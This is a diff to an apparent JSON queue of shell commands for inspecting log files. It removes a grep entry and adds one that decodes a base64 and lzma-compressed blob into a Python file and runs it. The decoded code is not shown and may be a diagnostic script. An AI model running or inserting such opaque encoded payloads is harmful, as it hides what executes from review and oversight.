@@ -2,15 +2,6 @@
  "mandos": [
   {
    "nombre": "g2",
-   "numero": 1798654923,
-   "modo": "ya",
-   "orden": "grep -aE \"RITMO\" /w/r/registros/mando-1798654798.txt | cut -c1-300; tail -3 /w/r/registros/mando-1798654798.txt | cut -c1-200",
-   "paquete": "",
-   "sha": "",
-   "firma": "efca2c3f790e2d7d174047666f36e1927f4e4bd18be1ebb9f03bd4f28dd9503e"
-  },
-  {
-   "nombre": "g2",
    "numero": 1798654942,
    "modo": "ya",
    "orden": "grep -aE \"Using configuration|default MoE\" /w/r/registros/mando-1798654798.txt | cut -c60-330 | sort | uniq -c",
@@ -44,6 +35,15 @@
    "paquete": "",
    "sha": "",
    "firma": "b25885eacc9261df8991e40152bc08dbd4f0fc24fd9fd34069e65d302c596a7c"
+  },
+  {
+   "nombre": "g2",
+   "numero": 1798656217,
+   "modo": "ya",
+   "orden": "echo /Td6WFoAAATm1rRGAgAhARYAAAB0L+Wj4AKpActdADSbSme4UjxzyvJlul3o+PswFnDW1vCf61sZYivRuGESa6AOQlyPHxdvLKQVvyyUY1B5rKVFMoyS+jurbePdn9aHduT4QtCQ4Lew2BsOjGKBGaj5zv/ESJFCrSrf/B3xT9UtcPbh/93J6UqJa/srgBgAi+2W7jmJ7Lueo5RK2hN+RmY3Vt5eLKVixuuoI/ueq2SVUOsiEEsEC8DK/EGyFO8Y5xpP4mrZuXeURMWFUIP/8HboNH1yR0ozEMtPrC8UxlOz43kUGtB/aRwtKoMAhcKTy9ma8sX0ExXZ5BAKNjjQmZB+tB4RQ/Tg92LEym6P8CKZ0cSiN283nRIGJ+pEYj/AGRiMIh/XFzAuc2r1bAwtKBePvBuLYsAAJSPjOjqYvWRlhrLYjXyg3+PrdxJyxkoQI/LmGCcCf2RBKpNxgUtTT3My5JcJwN+bcJfD5Scb2YAOEjJ6pJLvHX1B4p8N4rY7Ol4iPJL8Em0Ix5pVS82crkYu8D3vKNNkQoWLLIe/ZYe/odU46ndRWQRzNOd4hPfih3QzLmDq0WkRAiVPuXdyyrUia4FGZxb6BO1CpQbmc/ZClP1wX3ZjhZiKf6XCF7xiCt57aaLPo3C1AAAAHmqmO3RlPxoAAecDqgUAAL2+qauxxGf7AgAAAAAEWVo= | python3 -c 'import base64,lzma,sys;sys.stdout.write(lzma.decompress(base64.b64decode(sys.stdin.read())).decode())' > /w/por.py; python3 /w/por.py m1798656217 diag3",
+   "paquete": "",
+   "sha": "",
+   "firma": "42f762a366bf9ae4030ebda18f6130aa74ead5a5cc8ce18d33162ce22bbd82aa"
   }
  ]
 }
